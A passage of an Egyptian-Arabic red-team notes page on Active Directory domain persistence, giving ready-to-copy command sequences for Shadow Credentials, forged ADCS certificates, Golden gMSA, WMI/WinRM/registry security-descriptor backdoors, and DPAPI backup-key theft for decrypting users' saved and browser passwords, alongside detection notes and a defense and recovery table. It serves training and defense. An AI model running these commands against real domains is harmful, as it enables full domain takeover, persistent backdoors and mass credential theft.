+<p>خاصية <strong><code>msDS-KeyCredentialLink</code></strong> بتخزّن مفاتيح عامة (public keys) للـ <strong>Passwordless / WHfB authentication</strong>‏.‏ لو معاك <strong>Write</strong> على يوزر أو جهاز‏،‏ تقدر تحقن <strong>public key</strong> بتاعك في الخاصية دي ‏←‏ بعدها تعمل authentication كـ <strong>PKINIT</strong> (شهادة) باسم الهدف من غير ما تعرف باسورده‏،‏ وتطلّع الـ NT hash بتاعه كمان‏.‏</p>
+<p class="k k-note"><strong>الشرط‏:‏</strong> تكون عضو في <strong>Key Admins</strong> / <strong>Enterprise Key Admins</strong>‏،‏ أو معاك <strong>Write / GenericWrite / GenericAll</strong> على الهدف‏.‏</p>
+<figure><img src="images/diag-shadow-creds.png" alt="Shadow Credentials – مفتاحك في msDS-KeyCredentialLink" width="1500" height="606" loading="lazy" decoding="async"><figcaption>(1) key pair وشهادة self-signed ‏←‏ (2) الـ public key بيتكتب كـ KeyCredential على الهدف ‏←‏ (3-4) PKINIT كـ الهدف بالـ private key ‏←‏ TGT ‏←‏ (5) U2U ‏←‏ الـ <strong>NT hash</strong> بتاع الهدف (&quot;UnPAC-the-hash&quot;)‏.‏ الباسورد الحقيقي ماتغيّرش‏،‏ فالوصول بيعيش لحد ما حد يمسح الـ KeyCredential‏.‏</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">Whisker (C#) – يضيف المفتاح ويطلّع أمر Rubeus جاهز</bdi></span>
+Whisker.exe add /target:dcorp-adminsrv$
+Rubeus.exe asktgt /user:dcorp-adminsrv$ /certificate:&lt;base64&gt; /password:&quot;&lt;pass&gt;&quot; /ptt
+
+<span class="c"># <bdi dir="rtl">قائمة / حذف</bdi></span>
+Whisker.exe list /target:dcorp-adminsrv$
+Whisker.exe remove /target:dcorp-adminsrv$ /deviceid:&lt;guid&gt;</code></pre></div>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">pyWhisker (Linux) + Certipy لتسجيل الدخول والـ hash</bdi></span>
+pywhisker.py -d &quot;domain.local&quot; -u &quot;user&quot; -p &quot;pass&quot; --target &quot;victim$&quot; --action add
+certipy auth -pfx victim.pfx -dc-ip &lt;DC&gt;    <span class="c"> # <bdi dir="rtl">يطلّع TGT + NT hash</bdi></span></code></pre></div>
+<p class="k k-opsec"><strong>OPSEC / الكشف‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> راقب التعديل على <code>msDS-KeyCredentialLink</code> (Event 5136)‏.‏ تقنية نضيفة نسبيًا لأنها بتستخدم PKINIT شرعي‏،‏ بس التعديل على الخاصية ملحوظ لو فيه auditing‏.‏</p>
+<h2 id="AD-Domain-Persistence-s49"><span class="num">12‏.‏</span> Golden Certificate (ADCS) <a class="anchor" href="#AD-Domain-Persistence-s49" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/ForgeCert"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/ForgeCert</a>
+<a class="tool" dir="ltr" href="https://github.com/ly4k/Certipy"><svg aria-hidden="true"><use href="#i-git"/></svg>ly4k/Certipy</a></p>
+<h3 id="AD-Domain-Persistence-s50">الفكرة <a class="anchor" href="#AD-Domain-Persistence-s50" aria-label="لينك القسم ده">#</a></h3>
+<p>لو الدومين عليه <strong>ADCS</strong> (Certificate Services)‏،‏ الـ <strong>CA</strong> عنده <strong>private key</strong>‏.‏ لو سرقت الـ private key ده (من سيرفر الـ CA)‏،‏ تقدر <strong>تزوّر شهادات</strong> لأي يوزر‏،‏ والشهادات دي بتشتغل للـ authentication (PKINIT) طول ما شهادة الـ CA صالحة (<strong>سنين</strong>)‏.‏ ده أقوى من Golden Ticket لأن تدوير <code>krbtgt</code> مش بيأثر عليه‏.‏</p>
+<figure><img src="images/diag-golden-cert.png" alt="Golden Certificate – تزوير شهادات بمفتاح الـ CA" width="1500" height="556" loading="lazy" decoding="async"><figcaption>(1) أدمن على سيرفر الـ CA ‏←‏ export للـ CA cert والـ private key ‏←‏ (2) offline وفي أي وقت‏:‏ شهادة بـ UPN = <code>administrator@domain</code> ‏←‏ (3-4) PKINIT ‏←‏ TGT + NT hash للأدمن‏.‏ الشهادة المزوّرة <strong>عمرها ما اتصدرت</strong> فالـ revocation مش بيوقفها‏.‏</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">1) اسرق الـ CA private key من سيرفر الـ CA (كـ admin عليه)</bdi></span>
+SafetyKatz.exe &quot;crypto::certificates /systemstore:local_machine /store:my /export&quot; &quot;exit&quot;
+<span class="c"># <bdi dir="rtl">أو Certipy من Linux:</bdi></span>
+<span class="c"># <bdi dir="ltr">certipy ca -backup -ca 'CORP-CA' -u user@domain -p pass</bdi></span>
+
+<span class="c"># <bdi dir="rtl">2) زوّر شهادة لأي يوزر بالـ CA key</bdi></span>
+ForgeCert.exe --CaCertPath ca.pfx --CaCertPassword &lt;pass&gt; --Subject &quot;CN=User&quot; --SubjectAltName &quot;Administrator@domain.local&quot; --NewCertPath admin.pfx --NewCertPassword &lt;pass&gt;
+
+<span class="c"># <bdi dir="rtl">3) استخدم الشهادة للـ authentication</bdi></span>
+Rubeus.exe asktgt /user:Administrator /certificate:admin.pfx /password:&lt;pass&gt; /ptt</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> الخطوة 1 بتطلّع شهادة الـ CA + مفتاحها الخاص (ملف <code>.pfx</code>)‏.‏ الخطوة 2 بتعمل شهادة جديدة موقّعة بمفتاح الـ CA فتبان شرعية 100%‏.‏ الخطوة 3 بتدخل بيها‏.‏ (MITRE ATT&amp;CK‏:‏ <strong>T1649</strong>)‏.‏</p>
+<p class="k k-opsec"><strong>الكشف‏:‏</strong> صعب — الشهادات المزوّرة شرعية تقنيًا‏.‏ راقب export للـ CA private key‏،‏ وشهادات بأرقام serial مش موجودة في قاعدة بيانات الـ CA‏.‏</p>
+<blockquote>
+<p class="k k-lab"><strong>مثال تطبيقي‏:‏</strong> بعد ما بقينا Enterprise Admin‏،‏ دخلنا على سيرفر الـ CA وطلّعنا الـ CA certificate بالـ private key كـ <code>ca.pfx</code> (<code>certipy ca -backup</code> أو <code>SharpDPAPI certificates /machine</code>)‏.‏ بعد شهور‏،‏ والـ krbtgt اتغيّر مرتين‏:‏ <code>ForgeCert.exe --CaCertPath ca.pfx --CaCertPassword &lt;pass&gt; --Subject &quot;CN=User&quot; --SubjectAltName administrator@moneycorp.local --NewCertPath admin.pfx --NewCertPassword &lt;pass&gt;</code> ‏←‏ <code>Rubeus.exe asktgt /user:moneycorp\administrator /certificate:admin.pfx /password:&lt;pass&gt; /ptt</code> ‏←‏ رجعنا EA‏.‏ الحل الوحيد‏:‏ إعادة بناء الـ CA‏.‏</p>
+</blockquote>
+<h2 id="AD-Domain-Persistence-s51"><span class="num">13‏.‏</span> Golden gMSA <a class="anchor" href="#AD-Domain-Persistence-s51" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/Semperis/GoldenGMSA"><svg aria-hidden="true"><use href="#i-git"/></svg>Semperis/GoldenGMSA</a></p>
+<h3 id="AD-Domain-Persistence-s52">الفكرة <a class="anchor" href="#AD-Domain-Persistence-s52" aria-label="لينك القسم ده">#</a></h3>
+<p>باسوردات الـ <strong>gMSA</strong> (Group Managed Service Accounts) بتتولّد من <strong>KDS Root Key</strong> بتاع الدومين‏.‏ لو سرقت الـ KDS root key (محتاج صلاحيات عالية مرة واحدة)‏،‏ تقدر <strong>تحسب باسوردات كل الـ gMSA offline</strong> — دلوقتي وفي المستقبل — من غير أي وصول للدومين تاني‏.‏ ومفيش طريقة معروفة لتدوير الـ KDS root key ‏←‏ persistence شبه دائمة‏.‏</p>
+<figure><img src="images/diag-golden-gmsa.png" alt="Golden gMSA – حساب باسوردات الـ gMSA offline" width="1500" height="572" loading="lazy" decoding="async"><figcaption>(1) مرة واحدة كـ DA/EA‏:‏ <code>kdsinfo</code> ‏←‏ الـ KDS root key ‏←‏ (2) <code>gmsainfo</code> ‏←‏ الـ SID و <code>msDS-ManagedPasswordId</code> (أي يوزر يقدر يقراهم) ‏←‏ (3-4) <code>compute</code> ‏←‏ باسورد الـ gMSA النهارده <strong>وبعد كل تغيير جاي</strong>‏.‏</figcaption></figure>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">1) طلّع معلومات الـ gMSA</bdi></span>
+GoldenGMSA.exe gmsainfo
+
+<span class="c"># <bdi dir="rtl">2) اسرق الـ KDS root key (مرة واحدة، محتاج صلاحيات)</bdi></span>
+GoldenGMSA.exe kdsinfo
+
+<span class="c"># <bdi dir="rtl">3) احسب باسورد الـ gMSA offline</bdi></span>
+GoldenGMSA.exe compute --sid &lt;gMSA-SID&gt; --kdskey &lt;base64-kds-key&gt;</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> بعد ما تجيب الـ KDS root key‏،‏ حساب الباسوردات مش محتاج أي صلاحيات ولا اتصال بالدومين ‏←‏ تقدر تحسبها من برة تمامًا‏.‏</p>
+<p class="k k-opsec"><strong>الكشف‏:‏</strong> صعب جدًا — الحساب offline‏.‏ راقب قراءة الـ KDS root key object (<code>CN=Master Root Keys,CN=Group Key Distribution Service,...</code>)‏.‏</p>
+<h2 id="AD-Domain-Persistence-s53"><span class="num">14‏.‏</span> Security Descriptors (WMI / WinRM / Registry Backdoors) <a class="anchor" href="#AD-Domain-Persistence-s53" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/samratashok/RACE"><svg aria-hidden="true"><use href="#i-git"/></svg>samratashok/RACE</a>
+<a class="tool" dir="ltr" href="https://github.com/HarmJ0y/DAMP"><svg aria-hidden="true"><use href="#i-git"/></svg>HarmJ0y/DAMP</a></p>
+<h3 id="AD-Domain-Persistence-s54">الفكرة <a class="anchor" href="#AD-Domain-Persistence-s54" aria-label="لينك القسم ده">#</a></h3>
+<p>بدل tickets أو memberships‏،‏ بتعدّل الـ <strong>Security Descriptors</strong> (الـ ACLs) على خدمات ريموت على الـ DC بحيث <strong>يوزر عادي</strong> يقدر يعمل WMI / WinRM / يسحب hashes من غير ما يكون admin‏.‏ تعديل دائم وبيعيش بعد reboot‏.‏</p>
+<figure><img src="images/diag-security-descriptors.png" alt="Security Descriptor backdoors – WMI و PSRemoting و Remote Registry" width="1500" height="646" loading="lazy" decoding="async"><figcaption>بنعدّل الـ SDDL بتاع طريقة وصول ريموت على الـ DC لصالح يوزر عادي (<code>student1</code>)‏:‏ <strong>WMI</strong> (namespace <code>root\cimv2</code> + DCOM)‏،‏ أو <strong>PSRemoting</strong> (session configuration)‏،‏ أو <strong>Remote Registry</strong> (DAMP ‏←‏ hash الـ DC$ ‏←‏ Silver Ticket)‏.‏ مفيش تغيير في أي جروب‏.‏</figcaption></figure>
+<h4 id="AD-Domain-Persistence-s55">فهم الـ SDDL <a class="anchor" href="#AD-Domain-Persistence-s55" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>ace_type;ace_flags;rights;object_guid;inherit_object_guid;account_sid
+EX: A;CI;CCDCLCSWRPWPRCWD;;;SID</code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <code>A</code> = Allow‏،‏ والـ rights حروف (زي <code>CC</code>=Create Child‏،‏ <code>DC</code>=Delete Child‏،‏ <code>SW</code>=Self Write‏،‏ <code>RP</code>=Read Property‏،‏ <code>WP</code>=Write Property‏،‏ <code>WD</code>=Write DACL)‏.‏ و الـ SID في الآخر = لمين الصلاحية‏.‏</p>
+<h4 id="AD-Domain-Persistence-s56">فهم الـ SID <a class="anchor" href="#AD-Domain-Persistence-s56" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>S-1-5-21-&lt;DOMAIN_SID&gt;-1114
+ │ │ │                                        └── RID (1114)
+ │ │ └── Domain identifier
+ │ └── Identifier Authority (5 = NT Authority)
+ └── Revision</code></pre></div>
+<p class="k k-note"><strong>الـ Identifier Authority‏:‏</strong> <code>0</code>=Null‏،‏ <code>1</code>=World (مثلًا <code>S-1-1-0</code>=Everyone)‏،‏ <code>2</code>=Local‏،‏ <code>3</code>=Creator‏،‏ <code>5</code>=NT Authority‏.‏</p>
+<h4 id="AD-Domain-Persistence-s57">WMI ريموت لغير الأدمن <a class="anchor" href="#AD-Domain-Persistence-s57" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">RACE – على الـ DC لليوزر student1</bdi></span>
+Set-RemoteWMI -SamAccountName student1 -ComputerName dcorp-dc -namespace 'root\cimv2' -Verbose
+<span class="c"># <bdi dir="rtl">إزالة</bdi></span>
+Set-RemoteWMI -SamAccountName student1 -ComputerName dcorp-dc -namespace 'root\cimv2' -Remove -Verbose
+
+<span class="c"># <bdi dir="rtl">اختبار</bdi></span>
+Get-WmiObject -Class win32_operatingsystem -ComputerName dcorp-dc</code></pre></div>
+<h4 id="AD-Domain-Persistence-s58">WinRM (PowerShell Remoting) لغير الأدمن <a class="anchor" href="#AD-Domain-Persistence-s58" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code>Set-RemotePSRemoting -SamAccountName student1 -ComputerName dcorp-dc -Verbose
+Set-RemotePSRemoting -SamAccountName student1 -ComputerName dcorp-dc -Remove  <span class="c"> # <bdi dir="rtl">إزالة</bdi></span></code></pre></div>
+<p class="k k-warn">مش ثابت بعد باتشات أغسطس 2020‏.‏</p>
+<h4 id="AD-Domain-Persistence-s59">سحب الـ Hashes ريموت (Registry Backdoor – DAMP) <a class="anchor" href="#AD-Domain-Persistence-s59" aria-label="لينك القسم ده">#</a></h4>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">بصلاحيات admin على الـ DC: ازرع الـ backdoor لـ student1</bdi></span>
+Add-RemoteRegBackdoor -ComputerName dcorp-dc -Trustee student1 -Verbose
+
+<span class="c"># <bdi dir="rtl">بعدها كـ student1 (يوزر عادي): اسحب الـ hashes في أي وقت</bdi></span>
+Get-RemoteMachineAccountHash -ComputerName dcorp-dc -Verbose     <span class="c"> # <bdi dir="rtl">hash الجهاز</bdi></span>
+Get-RemoteLocalAccountHash   -ComputerName dcorp-dc -Verbose     <span class="c"> # <bdi dir="rtl">hashes الـ SAM المحلي</bdi></span>
+Get-RemoteCachedCredential   -ComputerName dcorp-dc -Verbose     <span class="c"> # <bdi dir="ltr">domain cached credentials</bdi></span></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <strong>DAMP</strong> بيعدّل الـ ACL على خدمة الـ Remote Registry ومفاتيح معيّنة‏،‏ فيخلي يوزر عادي يقدر يقرا الـ hashes (machine‏،‏ SAM‏،‏ cached) من بعيد في أي وقت‏.‏</p>
+<p class="k k-opsec"><strong>الكشف‏:‏</strong> راقب تعديلات الـ SDDL على services الريموت وخدمة Remote Registry‏،‏ وأي قراءة للـ SAM/SECURITY hives من حساب غير admin‏.‏</p>
+<h2 id="AD-Domain-Persistence-s60"><span class="num">15‏.‏</span> Domain DPAPI Backup Key <a class="anchor" href="#AD-Domain-Persistence-s60" aria-label="لينك القسم ده">#</a></h2>
+<p class="tools"><a class="tool" dir="ltr" href="https://github.com/GhostPack/SharpDPAPI"><svg aria-hidden="true"><use href="#i-git"/></svg>GhostPack/SharpDPAPI</a></p>
+<h3 id="AD-Domain-Persistence-s61">الفكرة <a class="anchor" href="#AD-Domain-Persistence-s61" aria-label="لينك القسم ده">#</a></h3>
+<p>كل الـ master keys بتاعة DPAPI ليوزرز الدومين بتتشفّر <strong>كمان</strong> بمفتاح RSA واحد على الـ DC اسمه <strong>Domain DPAPI Backup Key</strong> (عشان لو اليوزر نسي باسورده يقدر يرجّع بياناته)‏.‏ يعني اللي معاه المفتاح ده يقدر يفك <strong>بيانات DPAPI لأي يوزر في الدومين</strong>‏:‏ باسوردات المتصفحات‏،‏ الـ cookies‏،‏ الشهادات‏،‏ الـ saved credentials‏،‏ KeePass المحمي بـ DPAPI..‏.‏</p>
+<p>☠️ <strong>ليه أقوى persistence؟</strong> مايكروسوفت نفسها بتقول إن <strong>مفيش طريقة رسمية مدعومة لتغيير أو تدوير</strong> المفتاح ده على الـ DCs — يعني بيفضل صالح <strong>للأبد</strong> حتى بعد ما الـ krbtgt و كل الباسوردات تتغيّر‏.‏</p>
+<figure><img src="images/diag-dpapi-backupkey.png" alt="Domain DPAPI Backup Key" width="1500" height="593" loading="lazy" decoding="async"><figcaption>(1) مرة واحدة كـ DA‏:‏ <code>SharpDPAPI backupkey</code> ‏←‏ ملف <code>.pvk</code> ‏←‏ (2) بعد كده‏:‏ انسخ masterkey files اليوزر + الـ blobs ‏←‏ (3) كل masterkey ليه نسخة متشفّرة بالـ backup key ‏←‏ (4) فكّها ‏←‏ Credential Manager‏،‏ Vault‏،‏ browsers‏،‏ certificates‏.‏</figcaption></figure>
+<h3 id="AD-Domain-Persistence-s62">الاستخراج والاستخدام <a class="anchor" href="#AD-Domain-Persistence-s62" aria-label="لينك القسم ده">#</a></h3>
+<div class="code" dir="ltr"><button type="button" class="copy" lang="ar">انسخ</button><pre tabindex="0"><code><span class="c"># <bdi dir="rtl">بصلاحيات DA – بيسحب المفتاح من الـ DC (عن طريق LSA RPC)</bdi></span>
+SharpDPAPI.exe backupkey /nowrap
+SharpDPAPI.exe backupkey /file:key.pvk           <span class="c"> # <bdi dir="rtl">يحفظه كملف</bdi></span>
+
+<span class="c"># <bdi dir="rtl">بعد كده (في أي وقت): فك بيانات أي يوزر</bdi></span>
+SharpDPAPI.exe certificates /pvk:&lt;backupkey_base64&gt;
+SharpDPAPI.exe credentials  /pvk:key.pvk
+SharpDPAPI.exe triage       /pvk:key.pvk         <span class="c"> # <bdi dir="rtl">كل حاجة على الجهاز</bdi></span>
+SharpChrome.exe logins      /pvk:key.pvk         <span class="c"> # <bdi dir="rtl">باسوردات Chrome / Edge</bdi></span></code></pre></div>
+<p class="k k-note"><strong>الشرح‏:‏</strong> <code>backupkey</code> بيجيب الـ private key بتاع الـ backup key (<code>G$BCKUPKEY_...</code>)‏.‏ بعد كده لأي جهاز توصله (حتى كـ local admin بس)‏،‏ بتفك الـ master keys بتاعة <strong>كل</strong> اليوزرز اللي عملوا logon عليه‏،‏ وبيها تفك الـ blobs‏.‏ التفاصيل الكاملة لـ DPAPI في نوتة <strong>Windows-Local-PrivEsc</strong> (قسم DPAPI)‏.‏</p>
+<p class="k k-opsec"><strong>OPSEC / الكشف‏:‏</strong> <span class="sig med" role="img" aria-label="متوسط"></span> الاستخراج نفسه طلب <code>LsaRetrievePrivateData</code> على الـ DC (ممكن يتكشف بالـ Event 4662 على object الـ <code>BCKUPKEY</code> لو الـ auditing متفعّل)‏.‏ أما الاستخدام بعد كده فـ <strong>offline</strong> ومش بيسيب أثر على الـ DC‏.‏</p>
+<h2 id="AD-Domain-Persistence-s63">الدفاع والتعافي (Defense &amp; Recovery) <a class="anchor" href="#AD-Domain-Persistence-s63" aria-label="لينك القسم ده">#</a></h2>
+<div class="table" tabindex="0"><table><thead><tr>
+<th>التقنية</th>
+<th>التعافي / الحماية</th>
+</tr>
+</thead><tbody><tr>
+<td><strong>Golden / Diamond Ticket</strong></td>
+<td>غيّر باسورد <code>krbtgt</code> <strong>مرتين</strong> (بفاصل &gt; عمر أطول tgt) — مرة واحدة مش كفاية</td>
+</tr>
+<tr>
+<td><strong>Silver Ticket</strong></td>
+<td>دوّر باسوردات حسابات الخدمات والأجهزة‏،‏ فعّل <strong>PAC validation</strong> و AES</td>
+</tr>
+<tr>
+<td><strong>DSRM</strong></td>
+<td>دوّر الـ DSRM password يدوي‏،‏ راقب <code>DsrmAdminLogonBehavior</code></td>
+</tr>
+<tr>
+<td><strong>Custom SSP / Skeleton Key</strong></td>
+<td><strong>RunAsPPL</strong> + <strong>Credential Guard</strong>‏،‏ راقب <code>Security Packages</code> وتحميل DLL في LSASS</td>
+</tr>
+<tr>
+<td><strong>DCShadow / SID History</strong></td>
+<td>راقب تسجيل DCs جديدة‏،‏ افحص <code>sidHistory</code> بانتظام</td>
+</tr>
+<tr>
+<td><strong>AdminSDHolder</strong></td>
+<td>رجّع الـ ACL للـ default‏،‏ راقب <code>adminCount=1</code></td>
+</tr>
+<tr>
+<td><strong>ACL / DCSync backdoor</strong></td>
+<td>دقّق صلاحيات الـ replication على الـ domain root‏،‏ MDI على DCSync</td>
+</tr>
+<tr>
+<td><strong>Shadow Credentials</strong></td>
+<td>راقب <code>msDS-KeyCredentialLink</code> (Event 5136)‏،‏ قلّل أعضاء Key Admins</td>
+</tr>
+<tr>
+<td><strong>Golden Certificate</strong></td>
+<td>احمِ الـ CA private key (HSM)‏،‏ راقب export‏،‏ جدّد الـ CA لو اتسرب</td>
+</tr>
+<tr>
+<td><strong>Golden gMSA</strong></td>
+<td>احمِ الـ KDS root key كـ tier-0‏،‏ راقب قراءته</td>
+</tr>
+<tr>
+<td><strong>DPAPI Backup Key</strong></td>
+<td>مفيش تدوير رسمي ‏←‏ امنع الوصول لـ DA من الأساس (tiering)‏،‏ وراقب قراءة <code>BCKUPKEY</code> (Event 4662)</td>
+</tr>
+<tr>
+<td><strong>Registry / WMI backdoors</strong></td>
+<td>دقّق SDDL على services الريموت وخدمة Remote Registry</td>
+</tr>
+</tbody></table></div>
+<blockquote>
+<p>☠️ <strong>ملاحظة مهمة‏:‏</strong> بعد اختراق كامل للدومين (Domain compromise)‏،‏ الطريقة <strong>الوحيدة المضمونة</strong> للتخلص من كل الـ persistence هي إعادة بناء الـ Forest (أو على الأقل تدوير <strong>كل</strong> الأسرار‏:‏ krbtgt مرتين‏،‏ حسابات الخدمات‏،‏ الـ DSRM‏،‏ الـ CA key‏،‏ الـ KDS root key‏،‏ وفحص كل الـ ACLs و sidHistory و KeyCredentialLink)‏.‏ الـ DPAPI Domain Backup Keys تحديدًا <strong>مينفعش تتغيّر</strong>‏.‏</p>
+</blockquote>
+<h2 id="AD-Domain-Persistence-s64">المراجع <a class="anchor" href="#AD-Domain-Persistence-s64" aria-label="لينك القسم ده">#</a></h2>
+<ul>
+<li><a href="https://www.thehacker.recipes/ad/movement/kerberos/forged-tickets">The Hacker Recipes – Forged Tickets (golden / silver / diamond)</a></li>
+<li><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/index.html">HackTricks – Active Directory Methodology (Persistence)</a></li>
+<li><a href="https://book.hacktricks.wiki/en/windows-hardening/active-directory-methodology/security-descriptors.html">HackTricks – Security Descriptors</a></li>
+<li><a href="https://www.semperis.com/blog/golden-gmsa-attack/">Semperis – Golden gMSA Attack</a></li>
+<li><a href="https://www.hackingarticles.in/domain-persistence-golden-certificate-attack/">Hacking Articles – Domain Persistence‏:‏ Golden Certificate</a></li>
+<li><a href="https://attack.mitre.org/techniques/T1649/">MITRE ATT&amp;CK T1649 – Steal or Forge Authentication Certificates</a></li>
+<li><a href="https://adsecurity.org/?p=1906">adsecurity.org – Sneaky AD Persistence (AdminSDHolder)</a></li>
+<li><a href="https://www.ired.team/offensive-security-experiments/active-directory-kerberos-abuse/how-to-abuse-and-backdoor-adminsdholder-to-obtain-domain-admin-persistence">ired.team – Abuse AdminSDHolder for Domain Admin Persistence</a></li>
+<li><a href="https://github.com/jwardsmith/Active-Directory-Exploitation#rights-abuse-persistence-using-acls">GitHub – jwardsmith/Active-Directory-Exploitation (Rights Abuse)</a></li>
+</ul>
+
+</article>
+<nav class="pager" aria-label="النوتة السابقة والتالية"><a rel="prev" href="AD-Kerberos-Delegation.html"><span>اللي قبلها</span><b dir="ltr">Kerberos Delegation</b></a><a rel="next" href="AD-Trusts-Cross-Forest.html"><span>اللي بعدها</span><b dir="ltr">Trusts and Cross-Forest</b></a></nav>
+</main></div>
+<dialog class="search" aria-label="ابحث في النوتات"><form method="dialog"><input type="search" autocomplete="off" spellcheck="false" placeholder="مثلًا: RBCD أو DCSync أو باسورد" aria-label="ابحث في النوتات"><button>اقفل</button></form><p class="count" role="status"></p><ol class="results"></ol></dialog>
+<dialog class="zoom" aria-label="الصورة مكبّرة"><form method="dialog"><button>اقفل</button></form><div tabindex="0"><img alt=""></div></dialog>
+<script src="assets/site.js" defer></script>
+</body>
+</html>
